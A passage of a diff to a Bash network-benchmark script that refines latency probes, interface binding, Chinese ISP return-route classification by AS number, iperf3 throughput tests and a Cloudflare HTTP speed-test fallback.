+        IFS='|' read -r b_st _ b_ip <<<"$(resolve_outbound_binding "$stack")"
+        if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+            printf '|100\n'
+            return 0
+        fi
+    fi
+
     local target_host="$host"
     if [[ -z "$RAW_PROXY" ]]; then
         if [[ "$stack" == "4" ]]; then
@@ -13942,7 +18796,7 @@ probe_tcp_latency_stack() {
             fi
         else
             if [[ "$host" != *:* ]] && command -v getent >/dev/null 2>&1; then
-                target_host=$(getent ahostsv6 "$host" 2>/dev/null | awk 'NR==1 {print $1}')
+                target_host=$(getent ahostsv6 "$host" 2>/dev/null | awk '$1 ~ /:/ && $1 !~ /^::ffff:/ {print $1; exit}')
             fi
         fi
         if [[ -z "$target_host" ]]; then
@@ -13953,18 +18807,38 @@ probe_tcp_latency_stack() {
 
     local url_target="http://${target_host}:${tcp_port}"
     [[ "$target_host" == *:* && "$target_host" != \[* ]] && url_target="http://[${target_host}]:${tcp_port}"
+    local -a px_proto_args=(--http0.9)
+    if [[ -n "$RAW_PROXY" && "$tcp_port" == "443" ]]; then
+        url_target="https://${target_host}:443"
+        [[ "$target_host" == *:* && "$target_host" != \[* ]] && url_target="https://[${target_host}]:443"
+        px_proto_args=(-k)
+    fi
 
-    local ok=0 sum_ms="0" i t_out t_dns t_conn rc
+    local ok=0 sum_ms="0" i t_out t_base t_end rc
     for ((i = 1; i <= count; i++)); do
-        rc=0; t_dns="0"; t_conn="0"
-        t_out=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${stack}" --no-keepalive \
-            -H "Connection: close" -o /dev/null -s \
-            --connect-timeout 1.0 --max-time 1.3 -w '%{time_namelookup} %{time_connect}' "$url_target" 2>/dev/null) || rc=$?
-        IFS=' ' read -r t_dns t_conn <<<"$t_out"
-        if [[ "$rc" -ne 6 && "$rc" -ne 7 ]] && \
-           LC_ALL=C awk -v d="${t_dns:-0}" -v c="${t_conn:-0}" 'BEGIN { exit !(c + 0 > 0.000001 && (c - d) >= -0.001) }'; then
+        rc=0; t_base="0"; t_end="0"
+        if [[ -n "$RAW_PROXY" ]]; then
+            t_out=$(LC_ALL=C curl_s "$stack" "$url_target" "${px_proto_args[@]}" --no-keepalive \
+                -H "Connection: close" -o /dev/null -s \
+                --connect-timeout 2.2 --max-time 3.4 -w '%{time_pretransfer} %{time_starttransfer}' 2>/dev/null) || rc=$?
+        else
+            t_out=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${stack}" --no-keepalive \
+                -H "Connection: close" -o /dev/null -s \
+                --connect-timeout 1.0 --max-time 1.3 -w '%{time_namelookup} %{time_connect}' "$url_target" 2>/dev/null) || rc=$?
+        fi
+        IFS=' ' read -r t_base t_end <<<"$t_out"
+        local tcp_sample_ok=0
+        if [[ -n "$RAW_PROXY" ]]; then
+            [[ "$rc" -ne 6 && "$rc" -ne 7 && "$rc" -ne 28 ]] && tcp_sample_ok=1
+        else
+            # On direct TCP probes, libcurl populates time_connect > 0 only after SYN/SYN-ACK succeeds,
+            # even if a slow HTTP response or non-HTTP daemon later triggers --max-time (rc == 28).
+            [[ "$rc" -ne 6 && "$rc" -ne 7 ]] && tcp_sample_ok=1
+        fi
+        if ((tcp_sample_ok == 1)) && \
+           LC_ALL=C awk -v d="${t_base:-0}" -v c="${t_end:-0}" 'BEGIN { exit !(c + 0 > 0.000001 && d + 0 >= 0 && (c - d) >= -0.001) }'; then
             ((ok++))
-            sum_ms=$(LC_ALL=C awk -v s="$sum_ms" -v d="${t_dns:-0}" -v c="${t_conn:-0}" 'BEGIN {
+            sum_ms=$(LC_ALL=C awk -v s="$sum_ms" -v d="${t_base:-0}" -v c="${t_end:-0}" 'BEGIN {
                 rtt = (c - d) * 1000.0
                 if (rtt < 0.01) rtt = 0.01
                 printf "%.4f", s + rtt
@@ -14000,15 +18874,30 @@ probe_host_latency() {
     local fam="4"
     [[ $HAS_V4 -eq 0 && $HAS_V6 -eq 1 ]] && fam="6"
 
+    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
+        local b_st="" b_ip=""
+        IFS='|' read -r b_st _ b_ip <<<"$(resolve_outbound_binding "$fam")"
+        if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+            printf '|100\n'
+            return 0
+        fi
+    fi
+
     local ip_target="$host"
-    if [[ "$fam" == "4" && ! "$host" =~ ^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$ ]] && command -v getent >/dev/null 2>&1; then
-        local resolved
-        resolved=$(getent ahostsv4 "$host" 2>/dev/null | awk 'NR==1 {print $1}')
-        [[ -n "$resolved" ]] && ip_target="$resolved"
-    elif [[ "$fam" == "6" && "$host" != *:* ]] && command -v getent >/dev/null 2>&1; then
-        local resolved6
-        resolved6=$(getent ahostsv6 "$host" 2>/dev/null | awk 'NR==1 {print $1}')
-        [[ -n "$resolved6" ]] && ip_target="$resolved6"
+    if [[ -z "$RAW_PROXY" ]]; then
+        if [[ "$fam" == "4" && ! "$host" =~ ^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$ ]] && command -v getent >/dev/null 2>&1; then
+            local resolved
+            resolved=$(getent ahostsv4 "$host" 2>/dev/null | awk 'NR==1 {print $1}')
+            [[ -n "$resolved" ]] && ip_target="$resolved"
+        elif [[ "$fam" == "6" && "$host" != *:* ]] && command -v getent >/dev/null 2>&1; then
+            local resolved6
+            resolved6=$(getent ahostsv6 "$host" 2>/dev/null | awk '$1 ~ /:/ && $1 !~ /^::ffff:/ {print $1; exit}')
+            if [[ -z "$resolved6" ]]; then
+                printf '|100\n'
+                return 0
+            fi
+            ip_target="$resolved6"
+        fi
     fi
 
     if command -v ping >/dev/null 2>&1 && [[ -z "$RAW_PROXY" && -n "$ip_target" ]]; then
@@ -14050,14 +18939,38 @@ probe_host_latency() {
 # Fast 1.4s TCP port reachability & pure SYN/SYN-ACK handshake RTT check (excludes DNS lookup latency)
 probe_tcp_port_ms() {
     local host="$1" port="$2" fam="${3:-4}"
+    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
+        local b_st="" b_ip=""
+        IFS='|' read -r b_st _ b_ip <<<"$(resolve_outbound_binding "$fam")"
+        if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+            return 1
+        fi
+    fi
     local url_h="$host"
     [[ "$host" == *:* && "$host" != \[* ]] && url_h="[${host}]"
     local t_out t_dns="0" t_conn="0" http_rc=0
-    t_out=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -o /dev/null -s \
-        --connect-timeout 1.4 --max-time 1.7 -w '%{time_namelookup} %{time_connect}' "http://${url_h}:${port}" 2>/dev/null) || http_rc=$?
+    if [[ -n "$RAW_PROXY" ]]; then
+        local px_url="http://${url_h}:${port}"
+        local -a px_p_args=(--http0.9)
+        if [[ "$port" == "443" ]]; then
+            px_url="https://${url_h}:443"
+            px_p_args=(-k)
+        fi
+        t_out=$(LC_ALL=C curl_s "$fam" "$px_url" "${px_p_args[@]}" -o /dev/null -s \
+            --connect-timeout 2.0 --max-time 3.0 -w '%{time_pretransfer} %{time_starttransfer}' 2>/dev/null) || http_rc=$?
+    else
+        t_out=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -o /dev/null -s \
+            --connect-timeout 1.4 --max-time 1.7 -w '%{time_namelookup} %{time_connect}' "http://${url_h}:${port}" 2>/dev/null) || http_rc=$?
+    fi
     IFS=' ' read -r t_dns t_conn <<<"$t_out"
-    if [[ "$http_rc" -ne 6 && "$http_rc" -ne 7 ]] && \
-       LC_ALL=C awk -v d="${t_dns:-0}" -v c="${t_conn:-0}" 'BEGIN { exit !(c + 0 > 0.000001 && (c - d) >= -0.001) }'; then
+    local tcp_port_ok=0
+    if [[ -n "$RAW_PROXY" ]]; then
+        [[ "$http_rc" -ne 6 && "$http_rc" -ne 7 && "$http_rc" -ne 28 ]] && tcp_port_ok=1
+    else
+        [[ "$http_rc" -ne 6 && "$http_rc" -ne 7 ]] && tcp_port_ok=1
+    fi
+    if ((tcp_port_ok == 1)) && \
+       LC_ALL=C awk -v d="${t_dns:-0}" -v c="${t_conn:-0}" 'BEGIN { exit !(c + 0 > 0.000001 && d + 0 >= 0 && (c - d) >= -0.001) }'; then
         LC_ALL=C awk -v d="${t_dns:-0}" -v c="${t_conn:-0}" 'BEGIN {
             rtt = (c - d) * 1000.0
             if (rtt < 0.01) rtt = 0.01
@@ -14081,16 +18994,24 @@ classify_cn_return_route() {
         if (a == "4809") return "CN2"
         if (a == "23764") return "CTGNet"
         if (a == "4134") return "163"
-        if (a ~ /^(4811|4812|4813|4816|4835|4847|17638|23724)$/) return "CT"
+        if (a ~ /^(4811|4812|4813|4815|4816|4835|4842|4847|17638|17799|23724|38283|58461|58519|58539|58540|58541|58542|58543|58563|134762|134764|134770|137690|137693)$/) return "CT"
         if (a == "9929") return "9929"
         if (a == "10099") return "CUG"
         if (a == "4837") return "4837"
-        if (a ~ /^(17621|17622|17623|17816)$/) return "CU"
+        if (a ~ /^(4808|17621|17622|17623|17633|17816|17964|134542|134543|135061|136958|138421|140979)$/) return "CU"
         if (a == "58807") return "CMIN2"
         if (a == "58453") return "CMI"
         if (a == "9808") return "CMNET"
-        if (a ~ /^(24400|24444|24445|24547|56040|56041|56042|56044|56046|56047|56048)$/) return "CMCC"
+        if (a ~ /^(9394|24138|24400|24444|24445|24446|24547|56040|56041|56042|56044|56045|56046|56047|56048|134810|138407)$/) return "CMCC"
         if (a == "4538") return "CERNET"
+        if (a == "41378") return "Kirino"
+        if (a == "25820") return "IT7"
+        if (a == "54574") return "DMIT"
+        if (a == "3214") return "xTom"
+        if (a == "51847") return "Nearoute"
+        if (a == "137409") return "GSL"
+        if (a == "53667") return "FranTech"
+        if (a == "36352") return "ColoCrossing"
         if (a == "174") return "Cogent"
         if (a == "1299") return "Arelion"
         if (a == "2914") return "NTT"
@@ -14123,20 +19044,39 @@ classify_cn_return_route() {
         if (a == "20473") return "Choopa"
         return ""
     }
+    function is_cmin2_ip(addr,   o) {
+        # AS58807 (CMIN2) exclusively announces 223.120.128.0/17 & 223.118.32.0/24 (disjoint from AS58453 CMI 223.120.0.0/17)
+        if (split(addr, o, ".") != 4) return 0
+        if (o[1] == "223" && o[2] == "120" && (o[3] + 0) >= 128) return 1
+        if (o[1] == "223" && o[2] == "118" && (o[3] + 0) == 32) return 1
+        return 0
+    }
+    function is_ctgnet_ip(addr,   o, o3) {
+        # AS23764 (CTGNet) European/APAC peering subnets (disjoint from AS4134/AS4809)
+        if (split(addr, o, ".") != 4) return 0
+        o3 = o[3] + 0
+        if (o[1] == "5" && o[2] == "154" && (o3 == 130 || (o3 >= 144 && o3 <= 147) || (o3 >= 154 && o3 <= 159))) return 1
+        if (o[1] == "203" && o[2] == "20" && (o3 >= 136 && o3 <= 143)) return 1
+        if (o[1] == "202" && o[2] == "55" && ((o3 >= 1 && o3 <= 20) || o3 == 30)) return 1
+        return 0
+    }
     BEGIN {
         has_5943 = 0; first_5943 = 999; has_20297 = 0; first_20297 = 999
         has_4809 = 0; has_23764 = 0; has_4134 = 0
         has_9929 = 0; has_10099 = 0; has_4837 = 0
         has_58807 = 0; has_58453 = 0; has_9808 = 0
-        has_sb = 0; has_iij = 0
-        last_ms = ""; n_chain = 0
+        has_sb = 0; has_iij = 0; has_cn_hop = 0
+        last_ms = ""; n_chain = 0; valid_hops = 0
     }
     $1 ~ /^[0-9]+$/ {
         hop = $1 + 0
         ip = $2
+        if (ip != "" && ip != "*") valid_hops++
         ms = $4
         asn = $5
         sub(/^AS/, "", asn)
+        cntry = $6
+        prov = $7
         lbl = $9 " " $10
         llbl = tolower(lbl)
         if (ms ~ /^[0-9]+(\.[0-9]+)?$/ && ms + 0 > 0) {
@@ -14147,41 +19087,64 @@ classify_cn_return_route() {
             else last_ms = sprintf("%.0fms", v_ms)
         }
 
-        if (ip ~ /^59\.43\./) { has_5943 = 1; if (hop < first_5943) first_5943 = hop }
-        else if (ip ~ /^202\.97\./) { has_20297 = 1; if (hop < first_20297) first_20297 = hop }
-        else if (ip ~ /^218\.105\.|^210\.51\./ && (asn == "" || asn == "9929")) { has_9929 = 1 }
-        else if (ip ~ /^219\.158\./) { has_4837 = 1 }
-        else if (ip ~ /^223\.118\.|^223\.119\.|^223\.120\.|^223\.121\./ && asn != "58807") { has_58453 = 1 }
+        is_cmin2_pfx = (asn == "" && is_cmin2_ip(ip))
+        is_ctg_pfx   = (asn == "" && is_ctgnet_ip(ip))
 
-        if (asn == "4809" || llbl ~ /cn2/) has_4809 = 1
-        if (asn == "23764" || llbl ~ /ctgnet/) has_23764 = 1
-        if (asn == "4134") has_4134 = 1
-        if (asn == "9929") has_9929 = 1
-        if (asn == "10099") has_10099 = 1
-        if (asn == "4837") has_4837 = 1
-        if (asn == "58807" || llbl ~ /cmin2/) has_58807 = 1
-        if (asn == "58453") has_58453 = 1
-        if (asn == "9808") has_9808 = 1
+        if (ip ~ /^59\.43\./) { has_5943 = 1; has_cn_hop = 1; if (hop < first_5943) first_5943 = hop }
+        else if (ip ~ /^202\.97\./) { has_20297 = 1; has_cn_hop = 1; if (hop < first_20297) first_20297 = hop }
+        else if (ip ~ /^218\.105\.|^210\.51\./ && (asn == "" || asn == "9929")) { has_9929 = 1; has_cn_hop = 1 }
+        else if (ip ~ /^219\.158\./) { has_4837 = 1; has_cn_hop = 1 }
+        else if (is_cmin2_pfx) { has_58807 = 1; has_cn_hop = 1 }
+        else if (ip ~ /^223\.118\.|^223\.119\.|^223\.120\.|^223\.121\./ && asn != "58807") { has_58453 = 1; has_cn_hop = 1 }
+
+        if (asn == "4809" || llbl ~ /cn2/) { has_4809 = 1; has_cn_hop = 1 }
+        if (asn == "23764" || is_ctg_pfx || llbl ~ /(ctgnet|chinatelecomglobal)/) { has_23764 = 1; has_cn_hop = 1 }
+        if (asn == "4134") { has_4134 = 1; has_cn_hop = 1 }
+        if (asn == "9929") { has_9929 = 1; has_cn_hop = 1 }
+        if (asn == "10099") { has_10099 = 1; has_cn_hop = 1 }
+        if (asn == "4837") { has_4837 = 1; has_cn_hop = 1 }
+        if (asn == "58807" || is_cmin2_pfx || llbl ~ /cmin2/) { has_58807 = 1; has_cn_hop = 1 }
+        if (asn == "58453") { has_58453 = 1; has_cn_hop = 1 }
+        if (asn == "9808") { has_9808 = 1; has_cn_hop = 1 }
         if (asn == "17676") has_sb = 1
         if (asn == "2497") has_iij = 1
 
         ctag = asn_tag(asn)
+        if (ctag == "" && (is_ctg_pfx || llbl ~ /(ctgnet|chinatelecomglobal)/)) ctag = "CTGNet"
+        if (ctag == "" && (is_cmin2_pfx || llbl ~ /cmin2/)) ctag = "CMIN2"
         if (ctag == "" && ip ~ /^59\.43\./) ctag = "CN2"
         if (ctag == "" && ip ~ /^202\.97\./) ctag = "163"
         if (ctag == "" && ip ~ /^218\.105\./) ctag = "9929"
         if (ctag == "" && ip ~ /^219\.158\./) ctag = "4837"
         if (ctag == "" && ip ~ /^223\.(118|119|120|121)\./) ctag = "CMI"
+        is_cn_geo = (cntry == "CN" || cntry == "中国" || tolower(cntry) == "china" || \
+            prov ~ /(北京|上海|广东|天津|重庆|河北|山西|辽宁|吉林|黑龙江|江苏|浙江|安徽|福建|江西|山东|河南|湖北|湖南|海南|四川|贵州|云南|陕西|甘肃|青海|内蒙古|广西|西藏|宁夏|新疆)/)
+        if (ctag == "" && is_cn_geo) {
+            if (llbl ~ /(chinaunicom|china unicom|联通)/) ctag = "CU"
+            else if (llbl ~ /(chinamobile|china mobile|10086\.cn|移动)/) ctag = "CMCC"
+            else if (llbl ~ /(chinatelecom|china telecom|电信)/) ctag = "CT"
+        }
+        if (ctag ~ /^(CN2|CTGNet|163|CT|9929|CUG|4837|CU|CMIN2|CMI|CMNET|CMCC|CERNET)$/) has_cn_hop = 1
+        if (is_cn_geo || llbl ~ /(chinatelecom|china telecom|chinaunicom|china unicom|chinamobile|china mobile|cernet)/) {
+            has_cn_hop = 1
+        }
         if (ctag != "" && (n_chain == 0 || chain[n_chain] != ctag)) {
             chain[++n_chain] = ctag
         }
     }
     END {
+        if (valid_hops == 0) {
+            printf "fail|%s|-|-\n", (LANG_C == "en" ? "Unreach" : "路由不可达")
+            exit
+        }
         tier = "std"; badge = "Direct"
         if (ISP == "CM") {
             if (has_58807) {
                 tier = "gia"; badge = "CMIN2"
             } else if (has_5943 || has_4809) {
                 tier = "gia"; badge = "CN2->CM"
+            } else if (has_23764) {
+                tier = "gia"; badge = "CTGNet->CM"
             } else if (has_9929) {
                 tier = "gia"; badge = "9929->CM"
             } else if (has_58453 || has_9808) {
@@ -14190,14 +19153,18 @@ classify_cn_return_route() {
                 tier = "mid"; badge = "SoftBank"
             } else if (has_iij) {
                 tier = "mid"; badge = "IIJ"
-            } else {
+            } else if (has_cn_hop) {
                 tier = "std"; badge = (LANG_C == "en" ? "CM Direct" : "移动直连")
+            } else {
+                tier = "fail"; badge = (LANG_C == "en" ? "Incomplete" : "路由不完整")
             }
         } else if (ISP == "CU") {
             if (has_9929) {
                 tier = "gia"; badge = "CUII 9929"
             } else if (has_5943 || has_4809) {
                 tier = "gia"; badge = "CN2->CU"
+            } else if (has_23764) {
+                tier = "gia"; badge = "CTGNet->CU"
             } else if (has_58807) {
                 tier = "gia"; badge = "CMIN2->CU"
             } else if (has_10099 && has_4837) {
@@ -14210,8 +19177,10 @@ classify_cn_return_route() {
                 tier = "mid"; badge = "SoftBank"
             } else if (has_iij) {
                 tier = "mid"; badge = "IIJ"
-            } else {
+            } else if (has_cn_hop) {
                 tier = "std"; badge = (LANG_C == "en" ? "CU Direct" : "联通直连")
+            } else {
+                tier = "fail"; badge = (LANG_C == "en" ? "Incomplete" : "路由不完整")
             }
         } else {
             if (has_23764 && (has_5943 || has_4809)) {
@@ -14234,8 +19203,10 @@ classify_cn_return_route() {
                 tier = "mid"; badge = "SoftBank"
             } else if (has_iij) {
                 tier = "mid"; badge = "IIJ"
-            } else {
+            } else if (has_cn_hop) {
                 tier = "std"; badge = (LANG_C == "en" ? "CT Direct" : "电信直连")
+            } else {
+                tier = "fail"; badge = (LANG_C == "en" ? "Incomplete" : "路由不完整")
             }
         }
 
@@ -14260,15 +19231,34 @@ run_single_return_trace() {
     else
         fam="6"
         if command -v getent >/dev/null 2>&1; then
-            target_ip=$(getent ahostsv6 "$host" 2>/dev/null | awk 'NR==1 {print $1}')
+            target_ip=$(getent ahostsv6 "$host" 2>/dev/null | awk '$1 ~ /:/ && $1 !~ /^::ffff:/ {print $1; exit}')
         fi
-        [[ -z "$target_ip" ]] && return 0
+        if [[ -z "$target_ip" ]]; then
+            classify_cn_return_route "$isp" </dev/null >"${out_prefix}.sum"
+            return 0
+        fi
+    fi
+
+    local b_st="none" b_dev="" b_ip=""
+    if [[ -n "$USE_NIC" ]]; then
+        IFS='|' read -r b_st b_dev b_ip <<<"$(resolve_outbound_binding "$fam")"
+        if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+            classify_cn_return_route "$isp" </dev/null >"${out_prefix}.sum"
+            return 0
+        fi
     fi
 
     local raw_out=""
     if [[ -n "$nt_bin" ]]; then
         local -a nt_args=(-"$fam" -n -M -C -q 1 -m 22 --raw)
-        [[ -n "$USE_NIC" ]] && nt_args+=(-s "$USE_NIC")
+        if [[ "$b_st" == "ok" ]]; then
+            if is_valid_ipv4 "$USE_NIC" || is_valid_ipv6 "$USE_NIC"; then
+                [[ -n "$b_dev" ]] && nt_args+=(-d "$b_dev")
+                [[ -n "$b_ip" ]] && nt_args+=(-s "$b_ip")
+            elif [[ -n "$b_dev" ]]; then
+                nt_args+=(-d "$b_dev")
+            fi
+        fi
         raw_out=$(HOME="$WORK_ROOT/home" timeout 14 "$nt_bin" "${nt_args[@]}" "$target_ip" 2>/dev/null || true)
         local valid_hops
         valid_hops=$(awk -F'|' '$1 ~ /^[0-9]+$/ && $2 != "*" && $2 != "" {c++} END {print c+0}' <<<"$raw_out")
@@ -14280,7 +19270,14 @@ run_single_return_trace() {
             ((tcp_hops > valid_hops)) && raw_out="$tcp_out"
         fi
     elif command -v traceroute >/dev/null 2>&1; then
-        raw_out=$(LC_ALL=C timeout 14 traceroute -"$fam" -n -q 1 -w 1 -m 22 "$target_ip" 2>/dev/null | awk '
+        local -a tr_args=(-"$fam" -n -q 1 -w 1 -m 22)
+        if [[ "$b_st" == "ok" ]]; then
+            [[ -n "$b_dev" ]] && tr_args+=(-i "$b_dev")
+            if is_valid_ipv4 "$USE_NIC" || is_valid_ipv6 "$USE_NIC"; then
+                [[ -n "$b_ip" ]] && tr_args+=(-s "$b_ip")
+            fi
+        fi
+        raw_out=$(LC_ALL=C timeout 14 traceroute "${tr_args[@]}" "$target_ip" 2>/dev/null | awk '
             $1 ~ /^[0-9]+$/ {
                 hop = $1; ip = $2; ms = ""
                 for (i = 3; i <= NF; i++) if ($i ~ /^[0-9.]+$/ && $(i+1) == "ms") { ms = $i; break }
@@ -14318,8 +19315,28 @@ run_single_return_trace() {
 # Supports primary/backup endpoints ("host1:lo1:hi1;host2:lo2:hi2") + port-hopping
 # Output: up_mbps|down_mbps|ping_ms|retr|total_bytes
 # ==============================================================================
+# Populate _IPERF_BIND_ARGS=(-B <ip> [--bind-dev <dev>]) for -i <iface|ip>; returns 1 on stack mismatch
+_prepare_iperf3_bind_args() {
+    local iperf_bin="$1" fam="$2"
+    _IPERF_BIND_ARGS=()
+    [[ -z "$USE_NIC" ]] && return 0
+    local b_st="" b_dev="" b_ip=""
+    IFS='|' read -r b_st b_dev b_ip <<<"$(resolve_outbound_binding "$fam")"
+    if [[ "$b_st" == "mismatch" ]] || [[ "$b_st" == "ok" && -z "$b_ip" ]]; then
+        return 1
+    fi
+    [[ -n "$b_ip" ]] && _IPERF_BIND_ARGS+=(-B "$b_ip")
+    if [[ -n "$b_dev" && -n "$iperf_bin" ]] && "$iperf_bin" --help 2>&1 | grep -q -- '--bind-dev'; then
+        _IPERF_BIND_ARGS+=(--bind-dev "$b_dev")
+    fi
+    return 0
+}
+
 run_iperf3_single_endpoint() {
     local iperf_bin="$1" host="$2" port_lo="$3" port_hi="$4" threads="$5" dur="${6:-4}" fam="${7:-4}" known_rtt="${8:-}"
+    local -a _IPERF_BIND_ARGS=()
+    _prepare_iperf3_bind_args "$iperf_bin" "$fam" || return 1
+
     local ping_ms="$known_rtt"
     if [[ -z "$ping_ms" ]]; then
         ping_ms=$(probe_tcp_port_ms "$host" "$port_lo" "$fam" || true)
@@ -14337,16 +19354,10 @@ run_iperf3_single_endpoint() {
     local max_tries=5
     ((span < max_tries)) && max_tries="$span"
 
-    local bind_ip=""
-    if [[ -n "$USE_NIC" ]]; then
-        bind_ip=$(ip -"${fam}" -o addr show dev "$USE_NIC" 2>/dev/null | awk 'NR==1{sub(/\/.*/,"",$4);print $4}')
-    fi
-
     # 1. Send (Server -> Remote)
     for ((attempt = 0; attempt < max_tries; attempt++)); do
         port=$((port_lo + (base_off + attempt) % span))
-        local -a ip_args=(-"$fam" -c "$host" -p "$port" -P "$threads" -t "$dur" --connect-timeout 2500 -J)
-        [[ -n "$bind_ip" ]] && ip_args+=(-B "$bind_ip")
+        local -a ip_args=(-"$fam" -c "$host" -p "$port" -P "$threads" -t "$dur" --connect-timeout 2500 -J "${_IPERF_BIND_ARGS[@]}")
         j_out=$(timeout $((dur + 8)) "$iperf_bin" "${ip_args[@]}" 2>/dev/null || true)
         if [[ -n "$j_out" && "$j_out" != *"\"error\""* && "$j_out" == *"\"end\""* ]]; then
             IFS=$'\t' read -r up_mbps up_retr bytes_up send_min_rtt_us < <(
@@ -14357,7 +19368,7 @@ run_iperf3_single_endpoint() {
                     (([.end.streams[]?.sender.min_rtt // empty | numbers | select(. > 0 and . < 5000000)] | min) // 0)
                 ] | @tsv' <<<"$j_out" 2>/dev/null
             )
-            if awk -v v="${up_mbps:-0}" 'BEGIN { exit !(v + 0 > 0.1) }'; then
+            if LC_ALL=C awk -v v="${up_mbps:-0}" 'BEGIN { exit !(v + 0 > 0.1) }'; then
                 ok_send=1
                 break
             fi
@@ -14369,8 +19380,7 @@ run_iperf3_single_endpoint() {
     base_off=$(((base_off + 2) % span))
     for ((attempt = 0; attempt < max_tries; attempt++)); do
         port=$((port_lo + (base_off + attempt) % span))
-        local -a ip_args=(-"$fam" -c "$host" -p "$port" -P "$threads" -t "$dur" -R --connect-timeout 2500 -J)
-        [[ -n "$bind_ip" ]] && ip_args+=(-B "$bind_ip")
+        local -a ip_args=(-"$fam" -c "$host" -p "$port" -P "$threads" -t "$dur" -R --connect-timeout 2500 -J "${_IPERF_BIND_ARGS[@]}")
         j_out=$(timeout $((dur + 8)) "$iperf_bin" "${ip_args[@]}" 2>/dev/null || true)
         if [[ -n "$j_out" && "$j_out" != *"\"error\""* && "$j_out" == *"\"end\""* ]]; then
             IFS=$'\t' read -r down_mbps bytes_dn < <(
@@ -14379,7 +19389,7 @@ run_iperf3_single_endpoint() {
                     (.end.sum_received.bytes // 0)
                 ] | @tsv' <<<"$j_out" 2>/dev/null
             )
-            if awk -v v="${down_mbps:-0}" 'BEGIN { exit !(v + 0 > 0.1) }'; then
+            if LC_ALL=C awk -v v="${down_mbps:-0}" 'BEGIN { exit !(v + 0 > 0.1) }'; then
                 ok_recv=1
                 break
             fi
@@ -14403,7 +19413,7 @@ run_iperf3_single_endpoint() {
     fi
     [[ -z "$ping_ms" ]] && ping_ms="-"
     local tot_b
-    tot_b=$(awk -v a="${bytes_up:-0}" -v b="${bytes_dn:-0}" 'BEGIN { printf "%.0f", a + b }')
+    tot_b=$(LC_ALL=C awk -v a="${bytes_up:-0}" -v b="${bytes_dn:-0}" 'BEGIN { printf "%.0f", a + b }')
     printf '%s|%s|%s|%s|%s\n' "${up_mbps:-0}" "${down_mbps:-0}" "$ping_ms" "${up_retr:-0}" "$tot_b"
     return 0
 }
@@ -14448,7 +19458,7 @@ run_iperf3_endpoints_chain() {
     local iperf_bin="$1" endpoints_spec="$2" threads="$3" dur="${4:-4}" fam="${5:-4}" known_rtt="${6:-}"
     local -a eps_arr=()
     IFS=';' read -r -a eps_arr <<<"$endpoints_spec"
-    local ep h lo hi ep_rate res ep_idx=0
+    local ep h lo hi ep_rate res ep_idx=0 partial_res=""
     for ep in "${eps_arr[@]}"; do
         [[ -z "$ep" ]] && continue
         IFS=':' read -r h lo hi ep_rate <<<"$ep"
@@ -14459,41 +19469,80 @@ run_iperf3_endpoints_chain() {
         ((ep_idx++))
         res=$(run_iperf3_single_endpoint "$iperf_bin" "$h" "$lo" "$hi" "$threads" "$dur" "$fam" "$pass_rtt" || true)
         if [[ -n "$res" ]]; then
-            printf '%s|%s\n' "$res" "${ep_rate:-10G}"
-            return 0
+            local r_up="0" r_dn="0"
+            IFS='|' read -r r_up r_dn _ <<<"$res"
+            if LC_ALL=C awk -v u="${r_up:-0}" -v d="${r_dn:-0}" 'BEGIN { exit !(u + 0 > 0.1 && d + 0 > 0.1) }'; then
+                printf '%s|%s\n' "$res" "${ep_rate:-10G}"
+                return 0
+            fi
+            [[ -z "$partial_res" ]] && partial_res="${res}|${ep_rate:-10G}"
         fi
     done
+    if [[ -n "$partial_res" ]]; then
+        printf '%s\n' "$partial_res"
+        return 0
+    fi
     return 1
 }
 
-# Native Single-Thread HTTP Fallback via Cloudflare Anycast (when all TCP iperf3 ports blocked)
+# Native Single-Thread HTTP Fallback via Cloudflare Anycast (when all TCP iperf3 ports blocked or via -x proxy)
 run_cloudflare_single_thread_fallback() {
     local fam="${1:-4}"
-    local dl_bps ul_bps lat_ms="" up_file="$WORK_ROOT/.cf_up_payload.bin"
+    local dl_raw="" ul_raw="" dl_code="000" dl_bps="0" dl_sz="0" ul_code="000" ul_bps="0" ul_sz="0"
+    local lat_ms="" up_file="$WORK_ROOT/.cf_up_payload.bin"
     lat_ms=$(probe_tcp_port_ms "speed.cloudflare.com" 443 "$fam" || echo "-")
-    dl_bps=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -o /dev/null -s \
-        --connect-timeout 3 --max-time 8 -w '%{speed_download}' \
-        "https://speed.cloudflare.com/__down?bytes=100000000" 2>/dev/null || echo 0)
+    # Cloudflare __down enforces a strict <100,000,000-byte single-request limit (bytes=100000000 returns HTTP 403)
+    if [[ -n "$RAW_PROXY" ]]; then
+        dl_raw=$(LC_ALL=C curl_s "$fam" "https://speed.cloudflare.com/__down?bytes=50000000" \
+            -o /dev/null -s --connect-timeout 4 --max-time 10 -w '%{http_code} %{speed_download} %{size_download}' 2>/dev/null || true)
+    else
+        dl_raw=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -o /dev/null -s \
+            --connect-timeout 3 --max-time 8 -w '%{http_code} %{speed_download} %{size_download}' \
+            "https://speed.cloudflare.com/__down?bytes=50000000" 2>/dev/null || true)
+    fi
+    IFS=' ' read -r dl_code dl_bps dl_sz <<<"$dl_raw"
+    if [[ "$dl_code" != "200" ]] || ! LC_ALL=C awk -v s="${dl_sz:-0}" 'BEGIN { exit !(s + 0 > 0) }'; then
+        dl_bps="0"; dl_sz="0"
+    fi
+
     dd if=/dev/zero of="$up_file" bs=1M count=16 status=none 2>/dev/null || true
-    ul_bps=$(LC_ALL=C curl_q ${USE_NIC:+--interface "$USE_NIC"} -"${fam}" -H "Expect:" -o /dev/null -s \
-        --connect-timeout 3 --max-time 8 -X POST --data-binary "@$up_file" -w '%{speed_upload}' \
